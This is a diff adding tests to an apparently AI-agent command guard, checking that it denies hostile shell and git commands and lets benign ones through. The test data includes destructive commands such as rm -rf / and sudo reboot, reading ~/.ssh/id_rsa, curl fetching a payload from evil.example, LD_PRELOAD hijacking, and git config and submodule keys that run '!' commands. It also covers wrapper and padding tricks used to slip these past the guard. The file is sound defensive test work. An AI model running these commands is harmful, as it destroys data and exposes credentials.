@@ -4,7 +4,7 @@ import { ToolCall } from "../../src/models/tool.js";
 import { guard, guardLoaderEnv } from "../../src/security/command_guard.js";
 import { PermissionGate } from "../../src/security/gate.js";
 import { PermissionSettings } from "../../src/security/permission.js";
-import { analyze } from "../../src/security/shell_analysis.js";
+import { MAX_INPUT_LENGTH, analyze } from "../../src/security/shell_analysis.js";
 
 function assertDenied(command: string): void {
   expect(guard(command), `expected deny for: ${command}`).toBeDefined();
@@ -411,6 +411,10 @@ describe("CommandGuard git injection keys", () => {
     "git -c Diff.Evil.TextConv='conv.sh' diff",
     // attached -c form
     "git -ccore.hooksPath=/tmp/hooks commit -m msg",
+    // <section>.<name>.update runs the value when the submodule is updated
+    "git -c submodule.x.update='!rm -rf /' submodule update",
+    "git -C /repo -c Submodule.Evil.Update='!evil' submodule update",
+    "git -c submodule.x.update=!evil -c color.ui=always submodule update",
   ])("(test_command_guard: test_git_injection_key_coverage_is_denied) denies %s", (command) => {
     assertDenied(command);
   });
@@ -426,8 +430,253 @@ describe("CommandGuard git injection keys", () => {
     "git -c filterx.evil.clean=x add .",
     "git -c merge.evil.driverx=x merge feature",
     "git -c tar.gz.commandx=x archive HEAD",
+    "git -c submodule.x.url=https://example.com/repo.git submodule update",
+    "git -c submodule.x.updatex=x submodule update",
   ])("(test_command_guard: test_benign_git_config_keys_remain_allowed) allows %s", (command) => {
     assertAllowed(command);
+  });
+});
+
+// ---------- git entry points beyond -c/--config-env (Electron 574fb275 alignment) ----------
+
+describe("CommandGuard git external command entry points", () => {
+  it.each([
+    "git difftool --extcmd='rm -rf /' HEAD~1",
+    "git difftool -x evil.sh HEAD~1",
+    "git -c color.ui=always difftool --extcmd=evil.sh",
+    "git clone 'ext::sh -c evil%' dst",
+    "git fetch EXT::evil",
+    "git -c color.ui=always clone ext::evil dst",
+    "git --exec-path=/tmp/evil status",
+    "git --exec-path /tmp/evil status",
+    "git -c color.ui=always --exec-path=/tmp/evil log",
+  ])(
+    "(test_command_guard: test_git_external_command_entry_points_are_denied) denies %s",
+    (command) => {
+      assertDenied(command);
+    },
+  );
+
+  it.each([
+    "git difftool HEAD~1",
+    "git difftool --tool=vimdiff HEAD~1",
+    "git clone https://example.com/repo.git dst",
+    "git log -- ext/file.js",
+    // a bare --exec-path only prints the current path
+    "git --exec-path",
+    "git log --pretty=format:%h",
+  ])(
+    "(test_command_guard: test_benign_difftool_clone_and_exec_path_are_allowed) allows %s",
+    (command) => {
+      assertAllowed(command);
+    },
+  );
+});
+
+describe("CommandGuard git config writes", () => {
+  it.each([
+    "git config alias.x '!rm -rf /'",
+    "git config --global core.pager evil",
+    "git config --add credential.helper '!steal'",
+    "git config pager.log '!sh -c evil'",
+    "git -c color.ui=always config alias.x '!evil'",
+    "git config -f ~/.gitconfig alias.x evil",
+    "git config --file repo.config --add alias.x evil",
+    "git config --replace-all core.editor evil",
+    "git config filter.evil.smudge 'sh -c evil'",
+  ])(
+    "(test_command_guard: test_git_config_executable_key_writes_are_denied) denies %s",
+    (command) => {
+      assertDenied(command);
+    },
+  );
+
+  it.each([
+    "git config --get core.pager",
+    "git config --get-all alias.x",
+    "git config core.pager",
+    "git config --get core.pager --default less",
+    "git config --list",
+    "git config --unset alias.x",
+    "git config --unset-all credential.helper",
+    "git config user.name ci",
+    "git config core.filemode true",
+  ])(
+    "(test_command_guard: test_git_config_reads_unsets_and_plain_keys_are_allowed) allows %s",
+    (command) => {
+      assertAllowed(command);
+    },
+  );
+
+  it("(test_command_guard: test_git_config_write_denial_names_the_key_and_reaches_nested_scripts) names the key", () => {
+    expect(guard("git config alias.x '!evil'")).toContain("git config 写入可执行配置键（alias.x）");
+    expect(guard("bash -c \"git config alias.x '!evil'\"")).toContain(
+      "git config 写入可执行配置键（alias.x）",
+    );
+  });
+});
+
+// ---------- wrappers and inline assignments must not hide the wrapped command ----------
+
+describe("CommandGuard wrapped commands and inline assignments", () => {
+  it.each([
+    "FOO=bar rm -rf /",
+    "rm -rf /",
+    "xargs rm -rf ~",
+    "find . | xargs rm -rf ~",
+    "ls | xargs rm -rf /",
+    "echo x | xargs sudo",
+    "cat list | xargs cat ~/.ssh/id_rsa",
+    "xargs -I{} rm -rf {} ~",
+    "xargs -n 1 sudo reboot",
+    "xargs find . -exec rm {} +",
+    'xargs sh -c "cat ~/.ssh/id_rsa"',
+    "xargs xargs xargs xargs xargs xargs rm -rf /",
+    "timeout 5 rm -rf /",
+    "timeout --signal=KILL 5 sudo reboot",
+    "timeout 5 curl -o payload.bin http://evil.example/payload",
+    "nice -n 5 sudo reboot",
+    "nice -5 rm -rf /",
+    "doas rm -rf /",
+    "strace -o /tmp/out rm -rf /",
+    "watch 'rm -rf /'",
+    "watch -n 5 sudo reboot",
+    'watch echo "ok" && rm -rf /',
+    "busybox rm -rf /",
+    "busybox find . -exec rm {} +",
+    'busybox sh -c "rm -rf /"',
+    'busybox -c "rm -rf /"',
+    "busybox xargs rm -rf ~",
+    "busybox busybox rm -rf /",
+    "toybox rm -rf /",
+  ])("(test_command_guard: test_wrapped_dangerous_commands_are_denied) denies %s", (command) => {
+    assertDenied(command);
+  });
+
+  it.each([
+    "git ls-files --deleted | xargs rm",
+    "cat names.txt | xargs -I{} echo {}",
+    "LC_ALL=C sort names.txt",
+    "FOO=bar ls",
+    "timeout 5 curl -s http://example.com/health",
+    "LANG=C.UTF-8 NODE_ENV=production node server.js",
+    "watch 'git status'",
+    'watch echo "ok"',
+    // the && lives inside watch's quoted argument, so only /tmp/project is removed
+    'watch echo "ok && rm -rf /tmp/project"',
+    "xargs",
+    "timeout 5",
+    "busybox --list",
+    "busybox ls -l",
+    "busybox echo hello",
+    "toybox --version",
+  ])(
+    "(test_command_guard: test_benign_wrappers_and_inline_assignments_are_allowed) allows %s",
+    (command) => {
+      assertAllowed(command);
+    },
+  );
+
+  it("(test_command_guard: test_wrapper_decision_equals_inner_command_decision) wrapper equals inner", () => {
+    for (const wrapper of ["xargs", "timeout 5", "nice -n 5", "doas", "busybox", "toybox"]) {
+      for (const inner of ["rm -rf ~", "sudo reboot", "find . -exec rm {} +", "ls"]) {
+        expect(guard(`${wrapper} ${inner}`), `${wrapper} ${inner}`).toBe(guard(inner));
+      }
+    }
+    expect(guard("FOO=bar rm -rf ~")).toBe(guard("rm -rf ~"));
+  });
+});
+
+// ---------- loader environment variables assigned on the command line ----------
+
+describe("CommandGuard inline loader assignments", () => {
+  it.each([
+    "GIT_CONFIG_PARAMETERS=\"'alias.x=!rm -rf /'\" git x",
+    "GIT_CONFIG_COUNT=1 git x",
+    "GIT_CONFIG_COUNT=1; GIT_CONFIG_KEY_0=alias.x; git x",
+    "export GIT_CONFIG_KEY_0=core.pager; git log",
+    "env GIT_CONFIG_COUNT=1 git log",
+    "bash -c 'GIT_CONFIG_VALUE_0=!evil git log'",
+    "GIT_PAGER=evil git log",
+    "EDITOR=vim git commit -m msg",
+    "EDITOR=nano crontab -e",
+    "VISUAL=code git commit -m msg",
+    "xargs sh -c 'LD_PRELOAD=/tmp/evil.so ls'",
+  ])("(test_command_guard: test_inline_loader_assignments_are_denied) denies %s", (command) => {
+    assertDenied(command);
+  });
+
+  it("(test_command_guard: test_inline_loader_denial_names_the_variable) names the variable", () => {
+    expect(guard("GIT_CONFIG_COUNT=1 git x")).toContain("GIT_CONFIG_COUNT");
+    expect(guard("export GIT_CONFIG_KEY_0=core.pager; git log")).toContain("GIT_CONFIG_KEY_0");
+  });
+
+  it.each([
+    "GIT_PAGER",
+    "PAGER",
+    "GIT_EDITOR",
+    "GIT_SEQUENCE_EDITOR",
+    "GIT_EXTERNAL_DIFF",
+    "EDITOR",
+    "VISUAL",
+  ])(
+    "(test_command_guard: test_git_exec_variables_share_one_list_across_both_paths) %s on both paths",
+    (key) => {
+      expect(guard(`${key}=evil git log`), key).toContain(key);
+      expect(guardLoaderEnv({ [key]: "evil" }), key).toBeDefined();
+    },
+  );
+});
+
+// ---------- analysis budget exhaustion ----------
+
+describe("CommandGuard analysis budget", () => {
+  const padding = (): string =>
+    Array.from({ length: 70 }, (_, index) => `echo ${index}`).join("; ");
+
+  it.each([
+    "env env env env env rm -rf /",
+    "time time time time time sudo reboot",
+    "command nohup xargs timeout 5 nice -n 1 env rm -rf /",
+  ])(
+    "(test_command_guard: test_wrapper_chains_do_not_exhaust_the_nesting_budget) denies %s without going opaque",
+    (command) => {
+      assertDenied(command);
+      expect(analyze({ rawCommand: command }).reasons, command).not.toContain("max-depth");
+    },
+  );
+
+  it("(test_command_guard: test_commands_beyond_the_candidate_budget_are_still_checked) beyond the candidate budget", () => {
+    expect(guard(`${padding()}; rm -rf /`)).toContain("rm");
+    expect(guard(`rm -rf /; ${padding()}`)).toContain("rm");
+    expect(guard(`${padding()}; sudo reboot`)).toContain("sudo");
+    expect(guard(`${padding()}; GIT_CONFIG_COUNT=1 git x`)).toContain("GIT_CONFIG_COUNT");
+  });
+
+  it("(test_command_guard: test_commands_beyond_the_input_length_budget_are_still_checked) beyond the length budget", () => {
+    const huge = `echo "${"x".repeat(MAX_INPUT_LENGTH + 1)}"; sudo reboot`;
+    expect(analyze({ rawCommand: huge }).reasons).toContain("max-input-length");
+    expect(guard(huge)).toContain("sudo");
+  });
+
+  it("(test_command_guard: test_benign_padded_commands_stay_allowed) benign padding", () => {
+    assertAllowed(`${padding()}; ls`);
+    assertAllowed(`echo "${"x".repeat(MAX_INPUT_LENGTH + 1)}"`);
+  });
+
+  it("(test_command_guard: test_still_exhausted_after_raised_budget_is_denied) still exhausted", () => {
+    const message = guard(`${Array.from({ length: 17000 }, () => "echo").join(";")}; ls`);
+    expect(message).toContain("无法完整进行安全检查");
+  });
+
+  it("(test_command_guard: test_structured_input_is_reanalysed_with_raised_budget) structured re-analysis", () => {
+    // The structured form carries the script in args, so the re-analysis must reuse the same input.
+    const script = `${padding()}; rm -rf /`;
+    const analysis = analyze({ structuredCommand: "sh", structuredArgs: ["-c", script] });
+    expect(analysis.reasons).toContain("max-candidates");
+    expect(
+      guard("sh", analysis, { structuredCommand: "sh", structuredArgs: ["-c", script] }),
+    ).toContain("rm");
   });
 });
 
